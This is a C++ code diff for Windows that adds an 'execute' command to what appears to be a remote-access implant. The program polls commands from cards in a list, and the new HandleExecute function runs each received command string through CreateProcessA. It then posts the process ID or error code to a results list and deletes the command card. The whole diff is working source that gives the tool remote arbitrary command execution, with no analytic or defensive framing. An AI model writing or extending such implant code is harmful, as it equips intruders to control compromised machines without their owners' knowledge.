@@ -222,6 +222,41 @@ static void HandleCopy(const std::string& source, const std::string& destination
     PostResults("copy " + source + " " + destination, "\t1 file(s) copied.", resListId);
 }
 
+static void HandleExecute(const std::string& command, const std::string& resListId) {
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+
+    ZeroMemory(&si, sizeof(si));
+    si.cb = sizeof(si);
+    ZeroMemory(&pi, sizeof(pi));
+
+    // CreateProcess requires a modifiable char buffer
+    std::string cmd_buffer = command;
+
+    // Launch process
+    BOOL success = CreateProcessA(
+        NULL,               // Application name (parsed from command line if NULL)
+        &cmd_buffer[0],     // Command line string
+        NULL,               // Process security attributes
+        NULL,               // Thread security attributes
+        FALSE,              // Inherit handles
+        0,                  // Creation flags
+        NULL,               // Use parent environment
+        NULL,               // Use parent working directory
+        &si,                // Startup information
+        &pi                 // Process information
+    );
+
+    if (!success) {
+        PostResults(command, "Failed to execute. Windows Error Code: " + std::to_string(GetLastError()), resListId);
+        return;
+    }
+
+    PostResults(command, "Process started successfully (PID: " + std::to_string(pi.dwProcessId) + ").", resListId);
+
+    return;
+}
+
 static void CommandPollingLoop(const std::string& cmdListId, const std::string& resListId) {
     std::cout << "[Thread] Command polling started.\n";
     while (true) {
@@ -312,6 +347,10 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
                         }
                     }
                 }
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("execute ", 0) == 0) {
+                HandleExecute(command.substr(8), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (g_sessionActive) {
